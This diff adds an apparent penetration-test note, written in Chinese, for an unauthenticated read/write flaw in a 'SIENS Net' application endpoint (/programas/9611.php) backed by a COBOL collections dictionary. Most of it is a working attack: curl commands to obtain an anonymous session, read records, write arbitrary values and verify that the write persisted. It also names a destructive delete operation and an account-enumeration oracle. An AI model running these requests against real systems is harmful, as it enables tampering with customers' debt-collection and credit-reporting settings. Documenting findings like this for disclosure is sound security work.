@@ -1,0 +1,48 @@
+# SIENS Net /programas/9611.php 未授权读写全局催收 Situação 字典（第二实例本数据面）
+# 性质：一次匿名 GET /index.php 的成对会话即驱动 COBOL sns9611 读/写全局催收状态字典
+# 编码：ISO-8859-1；curl 必须 --noproxy '*'；每个子操作开全新会话且只发一次
+
+## 0. 数据面识别（先做，决定后面用哪组记录/参数）
+#   本数据面真实记录：003=VENDA ESTRUTURADA、005、010=JURÍDICO
+#   001/002/004/020/050 -> 'não cadastrado' 壳（~35.0KB）
+#   同主机另一数据面 002=COTA QUITADA 在此不存在 => 两个数据面互不可见
+#   codEmp(01/02/03/04) 对同一记录 003 回显一致（36677B），即租户字段不影响本数据面
+
+## 1. 成对取半匿名会话（Cookie 与 var sessao 同名同值，零登录）
+curl -sk --noproxy '*' -c ck.txt "https://<HOST>/index.php" -o index.html
+grep -o 'var sessao = "[^"]*"' index.html        # -> <SID>
+grep -i '^#HttpOnly' ck.txt                      # 32位名=32位值
+
+## 2. 基线回读 txt_processo=02（全新会话，只读一次）
+curl -sk --noproxy '*' -c c02 -b c02 "https://<HOST>/index.php" -o i.html
+SID=$(grep -o 'var sessao = "[^"]*"' i.html | cut -d'"' -f2)
+curl -sk --noproxy '*' -b c02 -X POST "https://<HOST>/programas/9611.php" \
+  -H "Content-Type: application/x-www-form-urlencoded" \
+  --data "idPopup=1&popup=S&mostraTitulo=N&txt_processo=02&txt_situacao=005&sessao=$SID" -o r005.html
+# 实测：200 / 36652B；txt_situacao_descr 与 25+ txt_15_* 催收开关，txt_15_qt_min_dd_pcl_atraso="00000"
+# 对照：003 -> 36677B(VENDA ESTRUTURADA)；010 -> 36645B(JURÍDICO)
+
+## 3. 未授权写入 txt_processo=03（第三条全新会话；全量回带该行字段，仅改目标字段）
+#   body = 第2步的全部 txt_* + txt_15_qt_min_dd_pcl_atraso=00055 + txt_processo=03 + txt_situacao=005 + idPopup/popup/mostraTitulo/sessao
+curl -sk --noproxy '*' -b cw -X POST "https://<HOST>/programas/9611.php" \
+  -H "Content-Type: application/x-www-form-urlencoded" \
+  --data "<全部txt_*字段>&txt_15_qt_min_dd_pcl_atraso=00055&txt_processo=03&txt_situacao=005&idPopup=1&popup=S&mostraTitulo=N&sessao=$SIDW" -o w.html
+# 实测：200 / 11604B -> 「Situação (005) gravada com sucesso.」
+
+## 4. 跨会话双盲回读（唯一可信的落盘判据）
+#   会话A(全新)读005取全表单 -> 会话W(全新)只写 qt=00055 -> 会话C(全新)只读005
+#   实测：会话C 得 txt_15_qt_min_dd_pcl_atraso="00055"（非本会话输入）=> 写库持久化成立
+#   注意：同一会话连续发多个 p=02 会被 COBOL 单次句柄污染成 ~35KB 空壳，据此判"未落盘"是误判
+
+## 5. 现场还原（本条已做）
+#   回填 txt_15_qt_min_dd_pcl_atraso=00000 走第3步 -> 「gravada com sucesso」
+#   第四条全新会话 p=02 回读 -> "00000"；二次用 00088 复现同样结果（证明可重复）
+
+## 6. 相关分支
+#   删除：txt_processo=04（破坏性，勿用于生产字典）
+#   同入口 0000.php desbloqSenha：5 态账号存在性枚举 oracle
+#   同主机另一记录/数据面（002=COTA QUITADA）需 txt_codemp=01&txt_acesso=00000001，见条目 siens-net-2nd-instance-9611-unauthorized-write
+
+## 影响面
+#   该字典控制 25+ 客户级催收行为：SERASA/SPC 负面上报阻断、Carta de Cobrança、
+#   Transferência、Jurídico、最大停留天数、下一阶段、URA/Web 访问阻断、重发、庭外通知、QBGar 报销等
